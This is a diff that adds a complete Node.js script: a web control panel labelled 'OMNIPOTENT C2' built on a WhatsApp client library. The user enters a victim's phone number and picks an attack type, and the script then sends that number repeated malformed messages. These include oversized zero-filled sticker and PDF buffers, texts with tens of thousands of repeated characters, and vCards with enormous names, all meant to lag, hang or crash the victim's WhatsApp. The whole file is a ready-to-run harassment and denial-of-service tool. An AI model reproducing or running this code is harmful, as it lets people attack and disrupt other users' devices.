@@ -1,0 +1,130 @@
+const { default: makeWASocket, useMultiFileAuthState, delay, fetchLatestBaileysVersion } = require("@whiskeysockets/baileys");
+const express = require('express');
+const http = require('http');
+const { Server } = require('socket.io');
+const qrcode = require('qrcode');
+const pino = require('pino');
+
+const app = express();
+const server = http.createServer(app);
+const io = new Server(server);
+const PORT = 3000;
+
+app.get('/', (req, res) => {
+    res.send(`
+        <html>
+            <head>
+                <title>ALIX LOZ | OMNIPOTENT C2</title>
+                <style>
+                    body { background: #0a0a0a; color: #00ff00; font-family: 'Segoe UI', monospace; margin: 0; padding: 20px; }
+                    .container { border: 2px solid #00ff00; padding: 20px; box-shadow: 0 0 40px #00ff00; max-width: 1000px; margin: auto; background: #000; }
+                    h1 { text-align: center; color: #ff0000; text-shadow: 0 0 20px #f00; letter-spacing: 10px; }
+                    .status-box { background: #111; padding: 10px; text-align: center; border: 1px solid #333; margin-bottom: 20px; font-weight: bold; }
+                    .grid { display: grid; grid-template-columns: 1fr 1fr; gap: 20px; }
+                    .box { border: 1px solid #00ff00; padding: 20px; background: #050505; }
+                    input, select, button { width: 100%; padding: 12px; margin: 8px 0; background: #000; color: #0f0; border: 1px solid #0f0; font-family: monospace; }
+                    button { background: #00ff00; color: #000; font-weight: bold; cursor: pointer; border: none; font-size: 16px; }
+                    button:hover { background: #ff0000; color: #fff; box-shadow: 0 0 20px #f00; }
+                    #logs { background: #000; height: 350px; overflow-y: scroll; border: 1px solid #333; padding: 10px; font-size: 11px; color: #0fa; }
+                    .danger-btn { background: #ff0000 !important; color: #fff !important; }
+                </style>
+            </head>
+            <body>
+                <div class="container">
+                    <h1>⚔️ ALIX LOZ OMNIPOTENT ⚔️</h1>
+                    <div id="status" class="status-box">SYSTEM: DISCONNECTED</div>
+                    <div id="qr-box" style="text-align:center;"></div>
+                    
+                    <div class="grid">
+                        <div class="box">
+                            <h3>[ MISSION CONTROL ]</h3>
+                            <input type="text" id="target" placeholder="TARGET (e.g. 601xxx)">
+                            <select id="attackType">
+                                <option value="nuklir">☢️ NUKLIR V2 (TOTAL KILL)</option>
+                                <option value="sticker">🌀 STICKER-CRASH (LAG LOOP)</option>
+                                <option value="vcard">💀 VCARD-GHOIB (DB KILLER)</option>
+                                <option value="catalog">📜 CATALOG-HANG (UI CRASH)</option>
+                                <option value="binary">⚡ QUICK-ELIMINATE (BYPASS)</option>
+                            </select>
+                            <input type="number" id="power" placeholder="POWER LEVEL (COUNT)" value="1">
+                            <button onclick="execute()" class="danger-btn">🔥 INITIATE ATTACK</button>
+                        </div>
+                        <div class="box">
+                            <h3>[ CONSOLE LOGS ]</h3>
+                            <div id="logs"></div>
+                        </div>
+                    </div>
+                </div>
+
+                <script src="/socket.io/socket.io.js"></script>
+                <script>
+                    const socket = io();
+                    socket.on('qr', (url) => { document.getElementById('qr-box').innerHTML = '<img src="'+url+'" width="200"><p>SCAN QR TO SYNC</p>'; });
+                    socket.on('connected', () => { 
+                        document.getElementById('status').innerText = 'SYSTEM: ONLINE | APEXMODEONLINE';
+                        document.getElementById('status').style.color = '#0f0';
+                        document.getElementById('qr-box').innerHTML = '';
+                    });
+                    socket.on('log', (msg) => {
+                        const l = document.getElementById('logs');
+                        l.innerHTML += '<div>[' + new Date().toLocaleTimeString() + '] ' + msg + '</div>';
+                        l.scrollTop = l.scrollHeight;
+                    });
+                    function execute() {
+                        socket.emit('attack_request', {
+                            target: document.getElementById('target').value,
+                            type: document.getElementById('attackType').value,
+                            power: document.getElementById('power').value
+                        });
+                    }
+                </script>
+            </body>
+        </html>
+    `);
+});
+
+async function runAlix() {
+    const { state, saveCreds } = await useMultiFileAuthState('omnipotent_session');
+    const sock = makeWASocket({ auth: state, logger: pino({ level: 'silent' }), printQRInTerminal: true });
+
+    sock.ev.on('creds.update', saveCreds);
+    sock.ev.on('connection.update', async (u) => {
+        if (u.qr) io.emit('qr', await qrcode.toDataURL(u.qr));
+        if (u.connection === 'open') io.emit('connected');
+    });
+
+    io.on('connection', (socket) => {
+        socket.on('attack_request', async (data) => {
+            const { target, type, power } = data;
+            const jid = target + "@s.whatsapp.net";
+            io.emit('log', '⚡ MISSION STARTED: ' + type.toUpperCase() + ' ON ' + target);
+
+            for (let i = 0; i < power; i++) {
+                try {
+                    if (type === 'nuklir') {
+                        const b = Buffer.alloc(1024*500, 'ALIX');
+                        await sock.sendMessage(jid, { sticker: b, contextInfo: { externalAdReply: { title: "☢️".repeat(5000), mediaType: 1, thumbnail: b } } });
+                        await sock.sendMessage(jid, { text: "ॵ".repeat(50000) });
+                    } else if (type === 'sticker') {
+                        await sock.sendMessage(jid, { sticker: Buffer.alloc(1024*1000, 'BUG'), mimetype: 'image/webp' });
+                    } else if (type === 'vcard') {
+                        const v = 'BEGIN:VCARD\\nVERSION:3.0\\nFN:' + 'ॵ'.repeat(30000) + '\\nEND:VCARD';
+                        await sock.sendMessage(jid, { contacts: { displayName: 'DEAD', contacts: [{ vcard: v }] } });
+                    } else if (type === 'catalog') {
+                        await sock.sendMessage(jid, { text: "ALIX LOZ" + " ".repeat(100000) + "ॵ".repeat(10000) });
+                    } else if (type === 'binary') {
+                        await sock.sendMessage(jid, { document: Buffer.alloc(1024*2048, 'ALIX'), mimetype: 'application/pdf', fileName: 'KILLER.pdf' });
+                    }
+                    io.emit('log', '>> Packet ' + (i+1) + ' Injected.');
+                    await delay(1200);
+                } catch (e) { io.emit('log', '❌ System Error.'); }
+            }
+            io.emit('log', '🏁 MISSION ACCOMPLISHED.');
+        });
+    });
+}
+
+server.listen(PORT, () => {
+    console.log('🌐 OMNIPOTENT PANEL: http://localhost:' + PORT);
+    runAlix();
+});
